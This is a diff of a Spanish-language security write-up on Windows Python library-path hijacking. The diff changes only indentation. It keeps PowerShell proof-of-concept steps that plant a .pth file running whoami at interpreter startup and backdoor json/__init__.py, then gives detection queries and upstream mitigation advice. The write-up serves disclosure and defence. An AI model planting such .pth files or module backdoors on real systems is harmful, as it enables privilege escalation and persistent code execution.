@@ -51,7 +51,7 @@ robocopy /E "$pythonDir\Lib" "$root\Lib" | Out-Null
 robocopy /E "$pythonDir\DLLs" "$root\Lib" | Out-Null
 New-Item "$root\Lib\site-packages" -ItemType Directory -Force | Out-Null
 'import subprocess;subprocess.run(["cmd.exe","/c","whoami > %TEMP%\\py-landmark.txt"],shell=False)' |
-Set-Content "$root\Lib\site-packages\audit.pth" -Encoding Ascii
+  Set-Content "$root\Lib\site-packages\audit.pth" -Encoding Ascii
 New-Item "$root\Modules" -ItemType Directory -Force | Out-Null
 New-Item "$root\Modules\Setup.local" -ItemType File -Force | Out-Null
 ```
@@ -62,7 +62,7 @@ Durante la inicialización normal del sitio, Python procesa los archivos `.pth` 
 No se requiere la ejecución durante el inicio. Después de reproducir el árbol de la biblioteca legítima, añade un backdoor a un módulo que un script privilegiado importe de forma predecible. Por ejemplo, añadir código al `Lib\json\__init__.py` plantado hace que se ejecute cuando la víctima importe `json`; elegir un módulo fiable, pero que no se importe universalmente, puede hacer que el trigger sea menos ruidoso.<sup>[[1]](#references)</sup>
 ```powershell
 'open(r"C:\Windows\Temp\json-import-token.txt","w").write(__import__("subprocess").check_output(["whoami"]).decode())' |
-Add-Content "$root\Lib\json\__init__.py" -Encoding Ascii
+  Add-Content "$root\Lib\json\__init__.py" -Encoding Ascii
 ```
 Esta variante aún hereda el token del proceso que realiza la importación, pero depende de que la aplicación objetivo importe el módulo modificado. Conserva el comportamiento del módulo original al probar software real; de lo contrario, la importación puede fallar antes de que se complete el flujo privilegiado previsto.<sup>[[1]](#references)</sup>
 
@@ -78,9 +78,9 @@ Los pivots útiles en el host son el landmark y el árbol de library inesperados
 ```powershell
 Get-Item C:\Modules\Setup.local -ErrorAction SilentlyContinue | Format-List FullName,CreationTime,LastWriteTime
 Get-ChildItem C:\Lib\site-packages -Filter *.pth -ErrorAction SilentlyContinue |
-Select-Object FullName,CreationTime,LastWriteTime
+  Select-Object FullName,CreationTime,LastWriteTime
 Get-ChildItem C:\Lib -Recurse -File -ErrorAction SilentlyContinue |
-Get-Acl | Where-Object Owner -notmatch 'TrustedInstaller|Administrators|SYSTEM'
+  Get-Acl | Where-Object Owner -notmatch 'TrustedInstaller|Administrators|SYSTEM'
 ```
 La corrección upstream elimina el fallback `VPATH\Modules\Setup.local` y hace que `pybuilddir.txt` sea el único indicador del árbol de compilación. Prefiere una compilación fija o una instalación por usuario gestionada con el administrador de instalación actual de Python. Cuando actualizar sea temporalmente imposible, protege el ancestro resuelto y precrea `Modules` con ACLs restrictivas; los archivos `._pth` controlados o `PYTHONHOME` también pueden alterar la detección, pero requieren pruebas de compatibilidad de la aplicación.<sup>[[1]](#references)[[2]](#references)[[3]](#references)</sup>
 
